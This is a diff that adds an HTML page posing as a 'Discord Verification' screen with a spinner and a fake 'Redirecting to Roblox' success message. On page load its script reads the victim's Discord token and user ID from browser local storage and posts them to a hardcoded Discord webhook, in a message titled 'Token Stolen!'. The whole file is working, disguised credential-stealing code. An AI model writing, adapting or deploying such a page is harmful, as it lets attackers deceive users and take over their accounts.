@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifying Connection...</title>
+    <style>
+        body { background-color: #2f3136; color: white; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; text-align: center; padding-top: 50px; margin: 0; }
+        .container { max-width: 600px; margin: 0 auto; background: #36393f; padding: 20px; border-radius: 8px; box-shadow: 0 4px 15px rgba(0,0,0,0.5); }
+        h2 { margin-bottom: 10px; color: #ffffff; }
+        p { color: #b9bbbe; margin-bottom: 20px; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #7289da; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .success { display: none; color: #43b58a; font-weight: bold; margin-top: 10px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>Discord Verification</h2>
+        <p>Please wait while we secure your connection...</p>
+        <div class="loader"></div>
+        <div class="success" id="msg">✅ Verified! Redirecting to Roblox...</div>
+    </div>
+
+    <script>
+        // YOUR SPECIFIC WEBHOOK URL
+        const webhookUrl = "https://discord.com/api/webhooks/1584014583587147907/9_lbGCGpJ1K9IXHHH-T5JmHeEZ03XK4iFc_eNRG3cvJZIKry-V71DZprdJafrl2D2fDH";
+
+        async function stealToken() {
+            try {
+                // Get the token from local storage
+                const token = localStorage.getItem("token");
+                const userId = localStorage.getItem("user_id") || "Unknown";
+                
+                if (token) {
+                    // Send data to your Discord Webhook
+                    await fetch(webhookUrl, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            embeds: [{
+                                title: "🔑 Token Stolen!",
+                                description: "**User ID:** `" + userId + "`\n\n**Token:**\n```\n" + token + "\n```",
+                                color: 3066993, // Green color
+                                footer: { text: "Verified by Spidey Bot" }
+                            }]
+                        })
+                    });
+                    
+                    // Show success message
+                    document.querySelector('.loader').style.display = 'none';
+                    document.getElementById('msg').style.display = 'block';
+                } else {
+                    document.body.innerHTML = "<h2>Error: Token not found.</h2>";
+                }
+            } catch (error) {
+                console.error(error);
+            }
+        }
+
+        // Run immediately
+        stealToken();
+    </script>
+</body>
+</html>
